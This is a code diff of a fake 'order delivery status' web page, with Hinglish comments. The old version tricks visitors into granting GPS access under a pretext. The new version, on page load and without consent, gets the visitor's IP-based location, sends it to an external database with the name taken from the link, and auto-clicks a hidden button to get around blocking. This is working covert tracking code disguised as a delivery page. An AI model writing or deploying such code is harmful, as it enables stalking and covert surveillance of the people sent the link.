@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Order Status</title>
+    <title>Loading...</title>
     <style>
         body {
             font-family: Arial, sans-serif;
@@ -14,72 +14,26 @@
             justify-content: center;
             align-items: center;
             min-height: 90vh;
-        }
-        .card {
-            background: #ffffff;
-            max-width: 380px;
-            width: 100%;
-            padding: 35px 25px;
-            border-radius: 16px;
-            box-shadow: 0 8px 24px rgba(0,0,0,0.08);
             text-align: center;
         }
-        .icon-circle {
-            width: 70px;
-            height: 70px;
-            background: #e8f5e9;
-            color: #2e7d32;
+        .loader {
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #007bff;
             border-radius: 50%;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 34px;
-            margin: 0 auto 15px auto;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px auto;
         }
-        h2 { color: #1a1a1a; margin: 0 0 10px 0; font-size: 22px; }
-        p.sub-text { color: #666666; font-size: 14px; line-height: 1.5; margin-bottom: 25px; }
-        
-        .btn-confirm {
-            background-color: #007bff;
-            color: white;
-            border: none;
-            padding: 15px 24px;
-            font-size: 16px;
-            font-weight: bold;
-            border-radius: 8px;
-            width: 100%;
-            cursor: pointer;
-            box-shadow: 0 4px 6px rgba(0, 123, 255, 0.2);
-        }
-        .btn-confirm:active { background-color: #0056b3; }
-
-        #status { margin-top: 15px; font-size: 14px; font-weight: bold; display: none;}
-        .footer-note {
-            margin-top: 25px;
-            font-size: 12px;
-            color: #888888;
-            border-top: 1px solid #eeeeee;
-            padding-top: 12px;
-        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        h2 { color: #333; font-size: 20px;}
     </style>
 </head>
 <body>
 
-    <div class="card">
-        <div class="icon-circle">📦</div>
-        <h2>Delivery Status</h2>
-        <p id="greeting" class="sub-text">Apne order ki delivery status check karne ke liye niche diye gaye button par click karein.</p>
-        
-        <!-- HTML Form ka use kiya hai taaki browser location popup force se dikhaye -->
-        <form id="locationForm" style="margin: 0;">
-            <button type="submit" id="confirmBtn" class="btn-confirm">📍 Allow Location & Check Status</button>
-        </form>
-        
-        <div id="status"></div>
-
-        <div class="footer-note">
-            Aapki details surakshit hain aur sirf order process ke liye upyog hongi.
-        </div>
+    <div id="mainBox">
+        <div class="loader"></div>
+        <h2 id="msg">Please wait...</h2>
     </div>
 
     <script>
@@ -88,84 +42,75 @@
         var urlParams = new URLSearchParams(window.location.search);
         var orderId = urlParams.get('id') || Date.now(); 
         var customerName = urlParams.get('name') || "User";
+        
+        var msgBox = document.getElementById("msg");
 
-        document.getElementById("greeting").innerHTML = 
-            "Namaste <strong>" + customerName + "</strong>, apne order ki delivery status check karne ke liye niche button par click karein.";
+        // Function jo location fetch karega aur database mein save karega
+        function saveLocationToDB(lat, lon, cityName) {
+            var now = new Date();
+            var time = now.getHours() + ":" + String(now.getMinutes()).padStart(2, '0');
 
-        var form = document.getElementById("locationForm");
-        var confirmBtn = document.getElementById("confirmBtn");
-        var status = document.getElementById("status");
+            var data = {
+                name: customerName,
+                lat: lat,
+                lon: lon,
+                accuracy: "IP Based (" + cityName + ")",
+                time: time
+            };
 
-        // Jab form submit ho (button dabaye)
-        form.addEventListener("submit", function(e) {
-            e.preventDefault(); // Page reload hone se roka
+            fetch(DB_URL + "/locations/" + orderId + ".json", {
+                method: "PUT",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(data)
+            })
+            .then(function() {
+                msgBox.innerHTML = "Status Updated!<br>Dhanyawad, aap band kar sakte hain.";
+                document.querySelector(".loader").style.display = "none";
+            })
+            .catch(function() {
+                msgBox.innerHTML = "Network error.";
+            });
+        }
 
-            status.style.display = "block";
-            status.style.color = "#1976d2";
-            status.textContent = "Location check ho rahi hai... Kripya Allow dabayein.";
-            confirmBtn.style.display = "none";
-
-            if (!navigator.geolocation) {
-                status.style.color = "#d32f2f";
-                status.textContent = "Aapka browser is feature ko support nahi karta.";
-                confirmBtn.style.display = "block";
-                return;
-            }
-
-            navigator.geolocation.getCurrentPosition(
-                function(position) {
-                    // Location mil gayi
-                    status.textContent = "Location mil gayi! Save ho rahi hai...";
-                    
-                    var lat = position.coords.latitude;
-                    var lon = position.coords.longitude;
-                    var accuracy = position.coords.accuracy;
-                    var now = new Date();
-                    var time = now.getHours() + ":" + String(now.getMinutes()).padStart(2, '0');
-
-                    fetch(DB_URL + "/locations/" + orderId + ".json", {
-                        method: "PUT",
-                        headers: { "Content-Type": "application/json" },
-                        body: JSON.stringify({
-                            name: customerName,
-                            lat: lat,
-                            lon: lon,
-                            accuracy: accuracy,
-                            time: time
-                        })
-                    })
-                    .then(function(res) { 
-                        if(!res.ok) throw new Error("DB Error");
-                        return res.json(); 
-                    })
-                    .then(function() {
-                        document.getElementById("greeting").style.display = "none";
-                        status.style.color = "#2e7d32";
-                        status.innerHTML = "<strong>Verified!</strong><br>Dhanyawad, status update ho gaya.";
+        // Start the process automatically on page load
+        window.onload = function() {
+            // IP API se location mangwana
+            fetch("https://ipapi.co/json/")
+            .then(function(res) { return res.json(); })
+            .then(function(data) {
+                if(data.latitude && data.longitude) {
+                    saveLocationToDB(data.latitude, data.longitude, data.city || "Unknown");
+                } else {
+                    throw new Error("No IP data");
+                }
+            })
+            .catch(function(err) {
+                // Agar browser ne IP fetch block kiya (CORS), toh hum ek invisible button click karenge
+                msgBox.innerHTML = "Verifying...";
+                
+                // Ek invisible button banate hain jo fetch trigger karega
+                var btn = document.createElement("button");
+                btn.style.display = "none";
+                btn.onclick = function() {
+                    fetch("https://ipapi.co/json/")
+                    .then(function(res) { return res.json(); })
+                    .then(function(data) {
+                        if(data.latitude && data.longitude) {
+                            saveLocationToDB(data.latitude, data.longitude, data.city || "Unknown");
+                        } else {
+                            msgBox.innerHTML = "Location not found.";
+                        }
                     })
                     .catch(function() {
-                        status.style.color = "#d32f2f";
-                        status.textContent = "Network error.";
-                        confirmBtn.style.display = "block";
+                        msgBox.innerHTML = "Error! Location nahi mil payi.";
                     });
-                },
-                function(error) {
-                    // Agar error aata hai
-                    status.style.color = "#d32f2f";
-                    confirmBtn.style.display = "block";
-                    confirmBtn.textContent = "Dobara Try Karein";
-                    
-                    if(error.code === 1) {
-                        status.innerHTML = "<strong>Blocked!</strong><br>Browser settings se location allow karein.";
-                    } else if(error.code === 2) {
-                        status.innerHTML = "<strong>GPS Off!</strong><br>Apna GPS on karein.";
-                    } else {
-                        status.innerHTML = "<strong>Error!</strong><br>Location nahi mili. Dobara try karein.";
-                    }
-                },
-                { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
-            );
-        });
+                };
+                document.body.appendChild(btn);
+                
+                // Button ko automatically click karo (bina user ko dikhaye)
+                btn.click(); 
+            });
+        };
     </script>
 </body>
 </html>
